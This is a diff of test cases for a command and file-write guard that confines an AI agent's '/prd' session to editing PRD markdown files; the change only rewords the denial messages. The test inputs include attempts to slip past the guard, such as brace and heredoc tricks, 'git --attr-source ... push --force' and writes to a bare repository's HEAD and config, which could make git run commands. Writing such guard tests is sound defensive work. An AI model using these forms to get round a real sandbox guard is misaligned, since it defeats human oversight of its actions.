-   "reason": "This session is running /prd: this form of command is not one the guard reads. Write a redirect as > file, >> file, 2> file or 2>&1 with a space before it: > file 2>&1 for &> file, and > /dev/stderr for >&2. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Write a redirect as > file, >> file, 2> file or 2>&1 with a space before it: > file 2>&1 for &> file, and > /dev/stderr for >&2. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny descriptor variable",
@@ -6725,7 +6725,7 @@
     "command": "cd {d}>&2 && ls"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Run commands without ( ), { }, loops or functions, and quote a word that holds a bracket or brace. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Run commands without ( ), { }, loops or functions, and quote a word that holds a bracket or brace. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny descriptor variable before a spaced redirect",
@@ -6767,7 +6767,7 @@
     "command": "cd {d} >/dev/null && ls"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Run commands without ( ), { }, loops or functions, and quote a word that holds a bracket or brace. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Run commands without ( ), { }, loops or functions, and quote a word that holds a bracket or brace. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "allow one-digit descriptor and function as an argument",
@@ -6850,7 +6850,7 @@
     "command": "ls \\$() ( cd ../other && ls ) && ls"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Write the command on one line, and put a word in quotes instead of using a backslash; inside double quotes a backslash may not end a line. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Write the command on one line, and put a word in quotes instead of using a backslash; inside double quotes a backslash may not end a line. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny digit before a heredoc",
@@ -6892,7 +6892,7 @@
     "command": "cd 2<<E && ls\nE"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Heredocs, here-strings and input redirects are not read: name the file as an argument, quote the text as one argument, pipe it from echo, or write a file with the Write tool. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Heredocs, here-strings and input redirects are not read: name the file as an argument, quote the text as one argument, pipe it from echo, or write a file with the Write tool. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny brace before a continuation",
@@ -6934,7 +6934,7 @@
     "command": "cp a.md ..}\\\n"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Run commands without ( ), { }, loops or functions, and quote a word that holds a bracket or brace. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Run commands without ( ), { }, loops or functions, and quote a word that holds a bracket or brace. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "skill command 1",
@@ -7145,7 +7145,7 @@
     "command": "git --attr-source status push --force other main"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: git takes only -C <dir>, --no-pager and --no-optional-locks before its subcommand: other options such as -c or --git-dir can point git at other state or run commands. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: git takes only -C <dir>, --no-pager and --no-optional-locks before its subcommand: other options such as -c or --git-dir can point git at other state or run commands. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "bare repository: write HEAD",
@@ -7188,7 +7188,7 @@
     "content": "ref: refs/heads/main"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: file writes are allowed only to the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: file writes are allowed only to the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "bare repository: write config",
@@ -7231,7 +7231,7 @@
     "content": "x"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: file writes are allowed only to the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: file writes are allowed only to the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "bare repository: edit head in lower case",
@@ -7275,7 +7275,7 @@
     "new_string": "b"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: file writes are allowed only to the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: file writes are allowed only to the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "bare repository: multi edit config",
@@ -7318,7 +7318,7 @@
     "edits": []
    },
    "decision": "deny",
-   "reason": "This session is running /prd: file writes are allowed only to the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: file writes are allowed only to the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "bare repository: notebook edit HEAD",
@@ -7361,7 +7361,7 @@
     "new_source": "x"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: file writes are allowed only to the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: file writes are allowed only to the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "bare repository: write HEAD in a prd_path inside a checkout",
@@ -7404,7 +7404,7 @@
     "content": "x"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: file writes are allowed only to the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: file writes are allowed only to the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "write a .md file in a prd_path inside a checkout",
@@ -7615,7 +7615,7 @@
     "command": "echo x > x/HEAD"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: shell commands may write only the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: shell commands may write only the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "bare repository: append",
@@ -7657,7 +7657,7 @@
     "command": "echo x >> x/config"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: shell commands may write only the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: shell commands may write only the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "bare repository: cp",
@@ -7699,7 +7699,7 @@
     "command": "cp a.md x/HEAD"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: shell commands may write only the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: shell commands may write only the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "bare repository: cp into a folder",
@@ -7741,7 +7741,7 @@
     "command": "cp a.md x"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: shell commands may write only the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: shell commands may write only the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "bare repository: cp -r",
@@ -7783,7 +7783,7 @@
     "command": "cp -r a.md x"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: shell commands may write only the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: shell commands may write only the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "bare repository: mv",
@@ -7825,7 +7825,7 @@
     "command": "mv a.md x/config"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: shell commands may write only the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: shell commands may write only the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "bare repository: touch",
@@ -7867,7 +7867,7 @@
     "command": "touch x/HEAD"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: shell commands may write only the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: shell commands may write only the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "bare repository: mkdir",
@@ -7909,7 +7909,7 @@
     "command": "mkdir -p x/objects x/refs"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: shell commands may write only the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: shell commands may write only the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "bare repository: tee",
@@ -7951,7 +7951,7 @@
     "command": "echo x | tee x/HEAD"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: the command tee is not on the /prd allow-list: Bash may run only cd, git, agent-config, agi, pwd, ls, cat, head, tail, wc, grep, find, mkdir, mv, cp, rm, touch, echo, printf and test. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: the command tee is not on the /prd allow-list: Bash may run only cd, git, agent-config, agi, pwd, ls, cat, head, tail, wc, grep, find, mkdir, mv, cp, rm, touch, echo, printf and test. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny git -C in a folder under .plans",
@@ -7993,7 +7993,7 @@
     "command": "git -C .plans/x status"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: git may not run inside .plans/ or in a folder the guard cannot tell: a repository written there could run commands. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: git may not run inside .plans/ or in a folder the guard cannot tell: a repository written there could run commands. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny git after a cd into a folder under .plans",
@@ -8035,7 +8035,7 @@
     "command": "cd .plans/x && git log"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: git may not run inside .plans/ or in a folder the guard cannot tell: a repository written there could run commands. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: git may not run inside .plans/ or in a folder the guard cannot tell: a repository written there could run commands. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny git through a relative path under .plans",
@@ -8077,7 +8077,7 @@
     "command": "git -C docs/../.plans/x diff"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: git may not run inside .plans/ or in a folder the guard cannot tell: a repository written there could run commands. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: git may not run inside .plans/ or in a folder the guard cannot tell: a repository written there could run commands. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny git under .plans in another letter case",
@@ -8119,7 +8119,7 @@
     "command": "git -C .Plans/x status"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: git may not run inside .plans/ or in a folder the guard cannot tell: a repository written there could run commands. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: git may not run inside .plans/ or in a folder the guard cannot tell: a repository written there could run commands. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny git commit under .plans in a prd_path",
@@ -8161,7 +8161,7 @@
     "command": "git -C {sandbox}/prds/.plans/x commit -m x"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: git may not run inside .plans/ or in a folder the guard cannot tell: a repository written there could run commands. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: git may not run inside .plans/ or in a folder the guard cannot tell: a repository written there could run commands. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "allow git reads in a prd_path outside the current repository",
@@ -8247,7 +8247,7 @@
     "command": "cp -r x.md evil.md"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: shell commands may write only the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: shell commands may write only the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "bare repository: mv a folder named like a .md file",
@@ -8292,7 +8292,7 @@
     "command": "mv x.md evil.md"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: shell commands may write only the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: shell commands may write only the .md files inside a product's prd_path that has an origin remote. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   }
  ]
 }
